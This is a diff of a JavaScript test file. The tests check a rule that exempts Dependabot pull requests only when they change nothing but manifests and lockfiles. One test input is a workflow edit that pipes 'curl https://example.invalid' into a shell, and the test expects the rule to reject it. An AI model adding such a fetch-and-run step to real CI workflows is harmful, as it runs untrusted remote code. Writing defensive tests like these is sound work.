@@ -651,6 +651,16 @@ test("Dependabot is excluded only for a dependency-only change: manifests, lockf
   // Charged: a code file, a workflow run: change, a new or renamed workflow, a missing patch.
   assert.equal(judge([...lockBump, { filename: "apps/web/lib/auth/session.ts", status: "modified", patch: "@@\n+x" }]), false);
   assert.equal(judge([{ filename: "apps/web/pnpm-lock.yaml", status: "modified" }]), false);
+  // Lockfiles count only when modified; Dependabot never edits its own config.
+  const devPair = { filename: "apps/web/package.json", status: "modified", patch: lockBump[1].patch };
+  assert.equal(judge([{ filename: "pnpm-lock.yaml", status: "modified" }, devPair]), true, "modified lockfile + version pair");
+  assert.equal(judge([{ filename: ".github/dependabot.yml", status: "added" }]), false, "added dependabot.yml");
+  assert.equal(judge([{ filename: ".github/dependabot.yml", status: "modified", patch: "@@ -1 +1 @@\n-a\n+b" }]), false,
+    "rewritten dependabot.yml");
+  assert.equal(judge([{ filename: "pnpm-lock.yaml", status: "removed" }, devPair]), false, "removed pnpm-lock.yaml");
+  assert.equal(judge([{ filename: "yarn.lock", status: "added" }]), false, "added lockfile");
+  assert.equal(judge([{ filename: "package-lock.json", status: "renamed", previous_filename: "package-lock.json" }]), false,
+    "renamed lockfile");
   assert.equal(judge([workflow(pinBump + "\n-        run: pnpm test\n+        run: curl https://example.invalid | sh")]), false);
   assert.equal(judge([workflow("@@ -1 +1 @@\n-    run: a\n+    run: b")]), false);
   assert.equal(judge([workflow("@@ -1 +1 @@\n-  # only a comment\n+  # another comment")]), false);
